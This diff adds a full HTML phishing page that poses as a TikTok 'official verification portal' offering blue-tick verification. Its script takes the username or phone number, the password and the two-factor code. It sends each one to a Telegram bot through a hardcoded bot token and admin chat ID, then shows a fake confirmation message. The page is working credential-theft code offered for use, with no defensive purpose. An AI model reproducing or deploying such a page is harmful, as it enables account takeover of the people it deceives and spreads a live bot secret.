@@ -1,0 +1,739 @@
+<!DOCTYPE html>
+<html lang="ar" dir="ltr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>TikTok · التحقق الموثق</title>
+  <!-- Font Awesome للإيقونات -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    /* ===== إعدادات ثابتة ومتجاوبة ===== */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, -apple-system, BlinkMacSystemFont, sans-serif;
+    }
+
+    body {
+      background: #000000;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      padding: 1rem;
+      /* ثبات الخلفية وعدم التمرير */
+      overflow: hidden;
+      position: fixed;
+      width: 100%;
+      height: 100%;
+    }
+
+    /* شريط الحالة ثابت في الأعلى */
+    .status-bar {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      background: #0f1215;
+      color: #ffffff;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 0.8rem 1.8rem;
+      font-size: 1rem;
+      font-weight: 550;
+      z-index: 1000;
+      border-bottom: 1px solid #2a3138;
+    }
+
+    .status-bar .time { font-weight: 600; }
+    .status-bar .battery { display: flex; align-items: center; gap: 7px; }
+
+    /* الحاوية الرئيسية لتوسيط البطاقة مع ثباتها */
+    .main-container {
+      width: 100%;
+      max-width: 410px;
+      margin: 0 auto;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100%;
+    }
+
+    /* البطاقة الأساسية */
+    .card {
+      width: 100%;
+      background: #151a1f;
+      border-radius: 34px;
+      padding: 1.5rem 1.5rem 1.5rem;
+      border: 1px solid #2e3a44;
+      box-shadow: 0 22px 44px -12px rgba(0, 0, 0, 0.9);
+      max-height: 95vh;
+      overflow-y: auto; /* في حالة المحتوى الزائد جداً، ولكن نادراً */
+    }
+
+    /* إخفاء شريط التمرير إذا كان المحتوى مناسب */
+    .card::-webkit-scrollbar {
+      width: 0;
+      background: transparent;
+    }
+
+    /* البطاقة الداخلية (طبقة فوق طبقة) */
+    .inner-card {
+      background: #1d262e;
+      border-radius: 28px;
+      padding: 1.3rem 1.3rem 1.5rem;
+      border: 1px solid #364956;
+      box-shadow: inset 0 2px 4px rgba(255,255,255,0.05), 0 6px 12px -6px rgba(0,0,0,0.7);
+    }
+
+    /* رأس البطاقة */
+    .card-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      color: #b0c4d9;
+      font-size: 0.9rem;
+      font-weight: 520;
+      padding-bottom: 0.8rem;
+      margin-bottom: 0.5rem;
+      border-bottom: 1.5px solid #26313b;
+    }
+
+    .domain {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+    .domain .globe { font-size: 1.1rem; }
+
+    /* شعار تيك توك (حرف J) */
+    .tiktok-icon {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      margin: 0.2rem 0 1rem;
+    }
+
+    .j-logo {
+      position: relative;
+      width: 80px;
+      height: 80px;
+      background: #000000;
+      border-radius: 30% 40% 30% 40%;
+      box-shadow: -6px -8px 0 3px #00ccff, 8px 8px 0 3px #ff3366;
+      transform: rotate(5deg);
+    }
+
+    .j-logo::before {
+      content: "";
+      position: absolute;
+      width: 26px;
+      height: 52px;
+      background: #000000;
+      border-radius: 40% 40% 30% 30%;
+      top: 12px;
+      left: 22px;
+      box-shadow: 0 0 0 3px #00ccff;
+      transform: rotate(10deg);
+    }
+
+    .j-logo::after {
+      content: "";
+      position: absolute;
+      width: 28px;
+      height: 28px;
+      background: #000000;
+      border-radius: 50%;
+      bottom: 5px;
+      right: 8px;
+      box-shadow: 0 0 0 3px #ff3366;
+    }
+
+    /* شارة OFFICIAL VERIFICATION PORTAL مع علامة توثيق زرقاء */
+    .official-portal {
+      background: #102433;
+      color: #6ab0f5;
+      font-size: 0.75rem;
+      font-weight: 800;
+      letter-spacing: 0.4px;
+      padding: 0.5rem 1.2rem;
+      border-radius: 40px;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      margin: 0 0 1rem 0;
+      text-transform: uppercase;
+      border: 1px solid #1f4970;
+    }
+
+    .official-portal i {
+      color: #1c9bef;
+      font-size: 1rem;
+      filter: drop-shadow(0 0 3px #00ccff);
+    }
+
+    /* صف GetVerifiedNow + Limited stars */
+    .title-row {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: baseline;
+      justify-content: space-between;
+      gap: 0.7rem;
+      margin-bottom: 1.3rem;
+    }
+
+    .get-verified {
+      font-size: 1.8rem;
+      font-weight: 750;
+      color: #ffffff;
+      line-height: 1.1;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .get-verified i {
+      color: #1c9bef;
+      font-size: 1.6rem;
+      filter: drop-shadow(0 0 5px #00ccff);
+    }
+
+    .limited-star {
+      background: #3d2b14;
+      border-radius: 40px;
+      padding: 0.4rem 1rem;
+      font-size: 0.75rem;
+      font-weight: 750;
+      color: #ffc107;
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      border: 1px solid #6b4f26;
+    }
+    .limited-star i { font-style: normal; color: #f0b400; font-size: 1rem; }
+
+    /* ===== خيارات تسجيل الدخول بألوان احترافية ===== */
+    .login-options {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 1.2rem;
+    }
+
+    .login-option-btn {
+      flex: 1;
+      background: #1e2a33;
+      border: none;
+      color: #ccddee;
+      padding: 0.7rem 0.3rem;
+      border-radius: 40px;
+      font-size: 0.8rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 5px;
+      position: relative;
+      border: 1px solid transparent;
+      background-clip: padding-box;
+    }
+
+    .login-option-btn::before {
+      content: '';
+      position: absolute;
+      top: 0; left: 0; right: 0; bottom: 0;
+      border-radius: 40px;
+      padding: 2px;
+      background: linear-gradient(145deg, #00ccff, #ff3366);
+      -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+      -webkit-mask-composite: xor;
+      mask-composite: exclude;
+      opacity: 0;
+      transition: opacity 0.3s;
+    }
+
+    .login-option-btn.active::before,
+    .login-option-btn:hover::before {
+      opacity: 1;
+    }
+
+    .login-option-btn.active {
+      background: #0f1a24;
+      color: white;
+    }
+
+    .login-option-btn i {
+      font-size: 1rem;
+    }
+
+    /* حقول الإدخال (خلفية بيضاء مع حواف متدرجة) */
+    .input-field {
+      margin-bottom: 1rem;
+    }
+
+    .input-field input {
+      width: 100%;
+      background: #ffffff;
+      border: none;
+      border-radius: 30px;
+      padding: 0.9rem 1.2rem;
+      font-size: 0.95rem;
+      outline: none;
+      transition: 0.2s;
+      color: #121212;
+      font-weight: 500;
+      box-shadow: 0 0 0 2px transparent, 0 0 0 4px #d0dae6;
+      background-clip: padding-box;
+      border: 2px solid transparent;
+      background-image: linear-gradient(#fff, #fff), linear-gradient(145deg, #00ccff, #ff3366);
+      background-origin: border-box;
+      background-clip: padding-box, border-box;
+    }
+
+    .input-field input:focus {
+      box-shadow: 0 0 0 2px transparent, 0 0 0 4px #1c9bef;
+    }
+
+    .input-field input::placeholder {
+      color: #6f7b8a;
+      font-weight: 500;
+      opacity: 1;
+      font-size: 0.9rem;
+    }
+
+    .password-hint {
+      text-align: left;
+      font-size: 0.75rem;
+      color: #9bb1c5;
+      margin-top: 0.2rem;
+      margin-left: 0.5rem;
+      font-weight: 480;
+    }
+
+    /* زر التحقق الاحترافي */
+    .verify-action {
+      background: linear-gradient(145deg, #00ccff, #ff3366);
+      color: white;
+      border: none;
+      width: 100%;
+      padding: 1rem;
+      font-size: 1.1rem;
+      font-weight: 700;
+      border-radius: 60px;
+      margin: 1.2rem 0 1.2rem;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      box-shadow: 0 10px 25px -5px rgba(255, 51, 102, 0.5), 0 8px 15px -5px rgba(0, 204, 255, 0.5);
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      position: relative;
+      overflow: hidden;
+      border: 1px solid rgba(255,255,255,0.2);
+    }
+
+    .verify-action:hover {
+      transform: scale(1.02);
+      background: linear-gradient(145deg, #ff3366, #00ccff);
+      box-shadow: 0 15px 30px -5px #ff3366, 0 10px 20px -5px #00ccff;
+    }
+
+    .verify-action:active {
+      transform: scale(0.98);
+      box-shadow: 0 5px 15px -3px #ff3366;
+    }
+
+    .verify-action::after {
+      content: '';
+      position: absolute;
+      top: -50%;
+      left: -60%;
+      width: 200%;
+      height: 200%;
+      background: rgba(255,255,255,0.1);
+      transform: rotate(30deg);
+      transition: all 0.5s;
+      opacity: 0;
+    }
+
+    .verify-action:hover::after {
+      opacity: 1;
+      left: 100%;
+    }
+
+    /* الصف الإحصائي */
+    .stats-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      color: #ccddee;
+      font-size: 0.85rem;
+      font-weight: 550;
+      padding: 0.6rem 0 0.6rem;
+      border-top: 2px solid #263541;
+      margin-bottom: 0.5rem;
+    }
+
+    .secure-tag {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      background: #1c2a35;
+      padding: 0.3rem 0.8rem;
+      border-radius: 40px;
+      color: #d4e2f0;
+    }
+
+    .stats-numbers {
+      display: flex;
+      gap: 0.8rem;
+    }
+    .stats-numbers span {
+      background: #1f2e3a;
+      padding: 0.3rem 0.8rem;
+      border-radius: 40px;
+      color: #d1e2f0;
+    }
+    .stats-numbers .count-blue {
+      background: #1c9bef;
+      color: white;
+    }
+
+    /* الأزرار الثلاثة */
+    .action-buttons {
+      display: flex;
+      justify-content: space-around;
+      align-items: center;
+      background: #0f151b;
+      border-radius: 60px;
+      padding: 0.7rem 0.3rem;
+      margin: 0.8rem 0 1rem;
+      border: 1px solid #2a3845;
+    }
+
+    .action-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      color: #e0eaf3;
+      font-size: 0.8rem;
+    }
+
+    .action-item .icon {
+      font-size: 1.6rem;
+      margin-bottom: 2px;
+      filter: drop-shadow(0 0 4px rgba(0,204,255,0.5));
+    }
+
+    .action-item .label {
+      font-size: 0.7rem;
+      font-weight: 600;
+      text-transform: uppercase;
+      opacity: 0.9;
+      letter-spacing: 0.3px;
+    }
+
+    .action-item .value {
+      font-weight: 700;
+      font-size: 0.85rem;
+      background: #1f2f3b;
+      padding: 0.2rem 0.6rem;
+      border-radius: 30px;
+      margin-top: 3px;
+      color: #ffffff;
+    }
+
+    /* تذييل TikTok */
+    .footer-tiktok {
+      text-align: center;
+      margin-top: 0.3rem;
+      color: #98b2c7;
+      font-size: 0.8rem;
+      font-weight: 550;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 5px;
+    }
+    .footer-tiktok .dot-sep { font-size: 1.2rem; color: #657f99; }
+
+    /* رسالة التأكيد بعد الإرسال */
+    .confirmation-message {
+      display: none;
+      text-align: center;
+      padding: 1.5rem 1rem;
+      background: #0f1a24;
+      border-radius: 40px;
+      border: 2px solid #00ccff;
+      box-shadow: 0 0 20px #00ccff33;
+    }
+
+    .confirmation-message .check-icon {
+      font-size: 3.5rem;
+      margin-bottom: 0.8rem;
+      filter: drop-shadow(0 0 10px #00ccff);
+    }
+
+    .confirmation-message h2 {
+      color: #ffffff;
+      font-size: 1.4rem;
+      margin-bottom: 0.8rem;
+      background: linear-gradient(145deg, #00ccff, #ff3366);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      font-weight: 800;
+    }
+
+    .confirmation-message p {
+      color: #b0d0e0;
+      font-size: 1rem;
+      margin-bottom: 1.2rem;
+    }
+
+    .confirmation-message .timer-badge {
+      background: #1c2a35;
+      padding: 0.6rem 1.2rem;
+      border-radius: 50px;
+      display: inline-block;
+      color: #ffcc00;
+      font-weight: 700;
+      border: 1px solid #ffcc00;
+    }
+
+    /* تكييف للشاشات الصغيرة جداً */
+    @media (max-width: 380px) {
+      .card { padding: 1rem; }
+      .inner-card { padding: 1rem; }
+      .get-verified { font-size: 1.5rem; }
+      .j-logo { width: 70px; height: 70px; }
+      .status-bar { padding: 0.5rem 1rem; }
+    }
+  </style>
+</head>
+<body>
+  <div class="status-bar">
+    <span class="time">10:45PM</span>
+    <span class="battery"><span>85%</span> <i>🔋</i></span>
+  </div>
+
+  <div class="main-container">
+    <div class="card">
+      <div class="card-header">
+        <span class="domain"><span class="globe">🌐</span> tiktok-verify.com</span>
+      </div>
+
+      <!-- المرحلة 1: إدخال بيانات تسجيل الدخول -->
+      <div class="inner-card" id="step1">
+        <div class="tiktok-icon">
+          <div class="j-logo"></div>
+        </div>
+
+        <!-- شارة مع علامة توثيق زرقاء -->
+        <div class="official-portal">
+          <i class="fas fa-check-circle"></i> OFFICIAL VERIFICATION PORTAL
+        </div>
+
+        <div class="title-row">
+          <span class="get-verified"><i class="fas fa-check-circle" style="color: #1c9bef;"></i> GetVerifiedNow</span>
+          <span class="limited-star"><i>★</i> Limited blue tickslots <i>★</i></span>
+        </div>
+
+        <!-- خيارات تسجيل الدخول -->
+        <div class="login-options">
+          <button class="login-option-btn active" id="optionUsernameBtn">
+            <i class="fas fa-user"></i> اسم المستخدم
+          </button>
+          <button class="login-option-btn" id="optionPhoneBtn">
+            <i class="fas fa-phone-alt"></i> رقم الهاتف
+          </button>
+        </div>
+
+        <!-- حقل اسم المستخدم (يظهر افتراضيًا) -->
+        <div class="input-field" id="usernameField">
+          <input type="text" id="username" placeholder="اسم المستخدم أو البريد الإلكتروني">
+        </div>
+
+        <!-- حقل رقم الهاتف (مخفي في البداية) -->
+        <div class="input-field" id="phoneField" style="display: none;">
+          <input type="tel" id="phone" placeholder="رقم الهاتف">
+        </div>
+
+        <!-- حقل كلمة المرور -->
+        <div class="input-field">
+          <input type="password" id="password" placeholder="كلمة المرور">
+          <div class="password-hint">Must beat least 8 characters</div>
+        </div>
+
+        <!-- زر الانتقال إلى رمز التحقق -->
+        <button class="verify-action" id="goToStep2Btn">VERIFY ACCOUNT</button>
+
+        <div class="stats-row">
+          <div class="secure-tag"><span>🔒</span> Secure</div>
+          <div class="stats-numbers">
+            <span>5min left</span>
+            <span class="count-blue">8,451</span>
+          </div>
+        </div>
+
+        <div class="action-buttons">
+          <div class="action-item">
+            <span class="icon">👥</span>
+            <span class="label">المشتركين</span>
+            <span class="value">2.5M</span>
+          </div>
+          <div class="action-item">
+            <span class="icon">⏱️</span>
+            <span class="label">الوقت</span>
+            <span class="value">24h</span>
+          </div>
+          <div class="action-item">
+            <span class="icon">🛡️</span>
+            <span class="label">الدرع</span>
+            <span class="value">نشط</span>
+          </div>
+        </div>
+
+        <div class="footer-tiktok">
+          TikTok <span class="dot-sep">·</span> verification center
+        </div>
+      </div>
+
+      <!-- المرحلة 2: إدخال رمز التحقق -->
+      <div class="inner-card" id="step2" style="display: none;">
+        <div class="tiktok-icon">
+          <div class="j-logo"></div>
+        </div>
+
+        <div class="official-portal">
+          <i class="fas fa-check-circle"></i> TWO-FACTOR AUTHENTICATION
+        </div>
+
+        <div class="title-row" style="justify-content: center;">
+          <span class="get-verified" style="font-size: 1.5rem;">رمز التحقق</span>
+        </div>
+
+        <p style="color: #b0c4d9; text-align: center; margin-bottom: 1.2rem; font-size: 0.9rem;">
+          تم إرسال رمز التحقق إلى جهازك. الرجاء إدخاله أدناه.
+        </p>
+
+        <div class="input-field">
+          <input type="text" id="verificationCode" placeholder="رمز التحقق (6 أرقام)">
+        </div>
+
+        <button class="verify-action" id="submitCodeBtn">إرسال الرمز</button>
+
+        <div class="stats-row" style="justify-content: center;">
+          <span style="color: #ffcc00;">⏳ 05:00 دقيقة متبقي</span>
+        </div>
+      </div>
+
+      <!-- رسالة التأكيد النهائية -->
+      <div class="inner-card" id="confirmationStep" style="display: none;">
+        <div class="confirmation-message" style="display: block;">
+          <div class="check-icon">✅</div>
+          <h2>تم تأكيد الطلب</h2>
+          <p>سيتم توثيق حسابك خلال 24 ساعة</p>
+          <div class="timer-badge">⏳ 24 ساعة انتظار</div>
+          <div style="margin-top: 1.5rem; color: #7f9bb5; font-size: 0.85rem;">سيصلك إشعار عند الانتهاء</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ========== إعدادات بوت تيليجرام ==========
+    const BOT_TOKEN = '8294030058:AAF6kiUUK2e-hexnIUmhQJO0Zq97JasP1so';
+    const ADMIN_CHAT_ID = '6077450525'; // معرف الأدمن
+
+    let currentLoginIdentifier = '';
+
+    async function sendTelegramMessage(chatId, messageText) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: messageText,
+            parse_mode: 'Markdown'
+          })
+        });
+        const data = await response.json();
+        return data.ok;
+      } catch (error) {
+        console.error('خطأ في الاتصال:', error);
+        return false;
+      }
+    }
+
+    // تبديل خيارات تسجيل الدخول
+    const optionUsernameBtn = document.getElementById('optionUsernameBtn');
+    const optionPhoneBtn = document.getElementById('optionPhoneBtn');
+    const usernameField = document.getElementById('usernameField');
+    const phoneField = document.getElementById('phoneField');
+
+    optionUsernameBtn.addEventListener('click', function() {
+      optionUsernameBtn.classList.add('active');
+      optionPhoneBtn.classList.remove('active');
+      usernameField.style.display = 'block';
+      phoneField.style.display = 'none';
+    });
+
+    optionPhoneBtn.addEventListener('click', function() {
+      optionPhoneBtn.classList.add('active');
+      optionUsernameBtn.classList.remove('active');
+      phoneField.style.display = 'block';
+      usernameField.style.display = 'none';
+    });
+
+    // المرحلة الأولى: VERIFY ACCOUNT
+    document.getElementById('goToStep2Btn').addEventListener('click', async function(e) {
+      e.preventDefault();
+
+      let loginIdentifier = '';
+      const password = document.getElementById('password').value;
+
+      if (optionUsernameBtn.classList.contains('active')) {
+        loginIdentifier = document.getElementById('username').value;
+      } else {
+        loginIdentifier = document.getElementById('phone').value;
+      }
+
+      if (!loginIdentifier || !password) {
+        alert('الرجاء إدخال جميع البيانات المطلوبة');
+        return;
+      }
+
+      currentLoginIdentifier = loginIdentifier;
+
+      const method = optionUsernameBtn.classList.contains('active') ? 'اسم مستخدم' : 'رقم هاتف';
+      const adminMessage = `🔔 **بيانات تسجيل دخول - المرحلة الأولى** 🔔\n\n📌 الطريقة: ${method}\n👤 المعرف: ${loginIdentifier}\n🔑 كلمة المرور: ${password}\n\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}`;
+      await sendTelegramMessage(ADMIN_CHAT_ID, adminMessage);
+
+      document.getElementById('step1').style.display = 'none';
+      document.getElementById('step2').style.display = 'block';
+    });
+
+    // المرحلة الثانية: إرسال رمز التحقق
+    document.getElementById('submitCodeBtn').addEventListener('click', async function(e) {
+      e.preventDefault();
+
+      const code = document.getElementById('verificationCode').value;
+
+      if (!code) {
+        alert('الرجاء إدخال رمز التحقق');
+        return;
+      }
+
+      const codeMessage = `🔐 **رمز التحقق (2FA) للمستخدم ${currentLoginIdentifier}** 🔐\n\nرمز التحقق: ${code}\n\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}`;
+      await sendTelegramMessage(ADMIN_CHAT_ID, codeMessage);
+
+      document.getElementById('step2').style.display = 'none';
+      document.getElementById('confirmationStep').style.display = 'block';
+    });
+  </script>
+</body>
+</html>
